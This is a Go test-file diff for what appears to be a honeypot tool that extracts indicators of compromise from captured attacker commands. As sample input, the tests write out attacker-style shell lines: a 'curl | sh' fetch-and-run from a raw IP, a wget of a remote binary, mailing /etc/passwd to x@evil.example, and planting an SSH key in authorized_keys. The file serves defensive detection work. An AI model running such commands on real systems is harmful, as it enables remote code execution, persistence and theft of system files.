@@ -1,6 +1,7 @@
 package main
 
 import (
+	"slices"
 	"strings"
 	"testing"
 )
@@ -77,11 +78,30 @@ func TestIOCFamilyKeyShared(t *testing.T) {
 	}
 }
 
+func TestIOCURLsAndEmails(t *testing.T) {
+	p := &Profile{Tags: map[string]bool{}}
+	p.trackCmd(`wget -t 1 http://94.102.61.22/b/amd64; curl -s http://188.34.190.1/x.sh | sh; mail x@evil.example < /etc/passwd; ping 8.8.8.8`)
+	got := strings.Join(p.URLs, " ")
+	if !strings.Contains(got, "http://94.102.61.22/b/amd64") || !strings.Contains(got, "http://188.34.190.1/x.sh") {
+		t.Fatalf("full URLs are IOCs, got %v", p.URLs)
+	}
+	if !slices.Contains(p.Emails, "x@evil.example") {
+		t.Fatalf("contact emails are IOCs, got %v", p.Emails)
+	}
+	// private and loopback URLs are ours, not the attacker's
+	p.trackCmd(`curl http://127.0.0.1:11434/api; curl http://10.20.6.8/x`)
+	for _, u := range p.URLs {
+		if strings.Contains(u, "127.0.0.1") || strings.Contains(u, "10.20.") {
+			t.Fatalf("internal URLs are not IOCs: %v", p.URLs)
+		}
+	}
+}
+
 func TestIOCDossierShowsKeys(t *testing.T) {
 	b := testBrain(t)
 	b.onShell(`{"event":{"Protocol":"SSH","SourceIp":"198.51.100.9","Status":"Start","ID":"k1"}}`)
 	b.onShell(`{"event":{"Protocol":"SSH","SourceIp":"198.51.100.9","Status":"Interaction","ID":"k1","Command":"echo ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC7junkjunkjunkjunkjunkjunkjunkjunkjunkjunkjunkjunkjunkjun >> .ssh/authorized_keys","CommandOutput":""}}`)
-	d := b.dossier("198.51.100.9")
+	d := lockedDossier(b, "198.51.100.9")
 	keys, _ := d["keys"].([]string)
 	if len(keys) == 0 {
 		t.Fatal("the dossier should list the planted key")
@@ -89,4 +109,12 @@ func TestIOCDossierShowsKeys(t *testing.T) {
 	if !strings.HasPrefix(keys[0], "ssh-rsa SHA256:") {
 		t.Fatalf("bad fingerprint %q", keys[0])
 	}
+}
+
+// lockedDossier builds a dossier under b.mu, as /api/dossier does: bans run in
+// goroutines and write the same maps.
+func lockedDossier(b *brain, ip string) map[string]any {
+	b.mu.Lock()
+	defer b.mu.Unlock()
+	return b.dossier(ip)
 }
